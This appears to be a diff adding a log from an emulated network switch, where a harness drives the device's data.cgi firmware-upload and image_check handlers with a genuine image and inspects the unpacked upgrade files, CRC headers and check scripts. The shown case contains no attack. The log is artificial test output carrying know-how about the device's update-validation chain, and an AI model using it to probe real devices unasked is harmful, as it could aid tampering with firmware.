+    rc=0 out=# echo '/www/cgi-bin/data.cgi < /tmp/body.bin > /tmp/out.txt 2> /tmp/err.txt' >>
+ /tmp/run.sh
+[  272.5s] GUEST$ echo 'echo cgi_rc=$?; cat /tmp/out.txt; echo; cat /tmp/err.txt' >> /tmp/run.sh
+    rc=0 out=
+[  358.2s] GUEST$ sh /tmp/run.sh
+    rc=0 out=cgi_rc=0
+Content-type: application/json
+
+{"cgi_res":{"file_name" : "v.imag","file_size" : 20715584,"errCode": 0,"message":""}}
+[  358.2s] GUEST$ cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+    rc=0 out=# cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+Content-type: application/json
+
+{"cgi_res":{"file_name" : "v.imag","file_size" : 20715584,"errCode": 0,"message":""}}
+119
+0
+[  359.1s] GUEST$ ls -la /tmp/Firmware.img; md5sum /tmp/Firmware.img
+    rc=0 out=9207_117__=$?
+-rw-r--r--    1 root     root      20715584 Dec 28 10:01 /tmp/Firmware.img
+3d6fe9cf83dc4ac696667566fb035be1  /tmp/Firmware.img
+[  359.1s] === case genuine: data.cgi image_check (the device's own validation chain)
+[  359.1s] GUEST$ echo 'export QUERY_STRING=image_check' > /tmp/run2.sh
+    rc=0 out=# echo 'export QUERY_STRING=image_check' > /tmp/run2.sh
+[  359.1s] GUEST$ echo 'export REQUEST_METHOD=POST' >> /tmp/run2.sh
+    rc=0 out=
+[  359.1s] GUEST$ echo 'export CONTENT_TYPE=application/x-www-form-urlencoded' >> /tmp/run2.sh
+    rc=0 out=
+[  359.2s] GUEST$ echo 'export CONTENT_LENGTH=0' >> /tmp/run2.sh
+    rc=0 out=
+[  359.2s] GUEST$ echo '/www/cgi-bin/data.cgi < /dev/null > /tmp/out2.txt 2> /tmp/err2.txt' >> /tmp/run2.sh
+    rc=0 out=# echo '/www/cgi-bin/data.cgi < /dev/null > /tmp/out2.txt 2> /tmp/err2.txt' >> /
+tmp/run2.sh
+[  359.2s] GUEST$ echo 'echo cgi_rc=$?; cat /tmp/out2.txt; echo; cat /tmp/err2.txt' >> /tmp/run2.sh
+    rc=0 out=# echo 'echo cgi_rc=$?; cat /tmp/out2.txt; echo; cat /tmp/err2.txt' >> /tmp/run2
+.sh
+[  363.1s] GUEST$ sh /tmp/run2.sh
+    rc=0 out=cgi_rc=0
+Content-type: application/json
+
+{"cgi_res":{"errCode": 0,"message":"1.00.02"}}
+[  363.1s] GUEST$ cat /tmp/out2.txt; echo; stat -c %s /tmp/out2.txt /tmp/err2.txt
+    rc=0 out=# cat /tmp/out2.txt; echo; stat -c %s /tmp/out2.txt /tmp/err2.txt
+Content-type: application/json
+
+{"cgi_res":{"errCode": 0,"message":"1.00.02"}}
+80
+0
+[  363.1s] GUEST$ ls -la /tmp/Firmware_holding.txt /tmp/cgi/cgic_progress
+    rc=0 out=# ls -la /tmp/Firmware_holding.txt /tmp/cgi/cgic_progress
+C_3519207_126__=$?
+-rw-r--r--    1 root     root             0 Dec 28 10:01 /tmp/Firmware_holding.txt
+-rw-r--r--    1 root     root             2 Dec 28 10:01 /tmp/cgi/cgic_progress
+[  363.2s] GUEST$ ls -la /tmp/upgrade /tmp/upgrade/image
+    rc=0 out=# ls -la /tmp/upgrade /tmp/upgrade/image
+/tmp/upgrade:
+total 4
+drwxr-xr-x    3 root     root            80 Dec 28 10:01 .?
+
+drwxrwxrwt    6 root     root           380 Dec 28 10:01 ..
+-rw-------    1 root     root           136 Dec 28 10:01 file_info.txt
+drwxr-xr-x    2 root     root           200 Dec 28 10:01 image
+
+/tmp/upgrade/image:
+total 20244
+drwxr-xr-x    2 root     root           200 Dec 28 10:01 .
+drwxr-xr-x    3 root     root            80 Dec 28 10:01 ..
+-rwxrwxr-x    1 1000     1000            43 Aug 31  2022 firmware_information.txt
+-rw-r--r--    1 root     root           151 Dec 28 10:01 image.txt
+-rwxrwxr-x    1 1000     1000           270 Aug 31  2022 iss_imagecheck.sh
+-rwxrwxr-x    1 1000     1000          3083 Aug 31  2022 iss_imageupgrade.sh
+-rwxrwxr-x    1 1000     1000          3025 Aug 31  2022 iss_nand_imageupgrade.sh
+-rwxrwxr-x    1 1000     1000          4162 Aug 31  2022 iss_nand_imageupgrade_with_rescue.sh
+-rw-rw-r--    1 1000     1000      20695671 Aug 31  2022 series_vmlinux.bix
+-rwxrwxr-x    1 1000     1000           253 Aug 31  2022 supportlist.txt
+[  363.2s] GUEST$ cat /tmp/upgrade/file_info.txt
+    rc=0 out=# cat /tmp/upgrade/file_info.txt
+Filename: Firmware.img
+magic number: 0x09600001
+date: 2022/8/31 06:24
+size: 20715520
+Vendor: senao
+version: 1.00.02
+module: IMG-1.00.02
+[  363.2s] GUEST$ cat /tmp/upgrade/image/image.txt
+    rc=0 out=magic number: 0x93000000
+header crc: 0x83d247e5
+date: 2022/8/31 14:24
+filesize: 20695607
+Data crc: 0xa30cb66f
+Module: IMG-1.00.02 
+Model: 
+CheckFlag:1
+[  363.5s] GUEST$ md5sum /tmp/upgrade/image/series_vmlinux.bix
+    rc=0 out=30__=$?
+d54be30305359b806413fc959ea865e8  /tmp/upgrade/image/series_vmlinux.bix
+[  363.6s] GUEST$ cd /tmp/upgrade/image; ./iss_imagecheck.sh 0x60520003
+    rc=0 out=# cd /tmp/upgrade/image; ./iss_imagecheck.sh 0x60520003
+3519207_131__=$?
+0
+[  363.6s] GUEST$ ls /etc/sophos
+    rc=1 out=# ls /etc/sophos
+ls: /etc/sophos: No such file or directory
+[  363.6s] GUEST$ cat /tmp/Env_Info.txt
+    rc=0 out=# cat /tmp/Env_Info.txt
+SERIES_MAGIC:09600001
+SERIES_NAME:TEG-RTL93xx
+MAGIC_NUMBER:0x60520003
+[  363.6s] === DONE
+[  363.7s] runtime closed
+[  363.9s] host HTTP fixture stopped
+exit=0
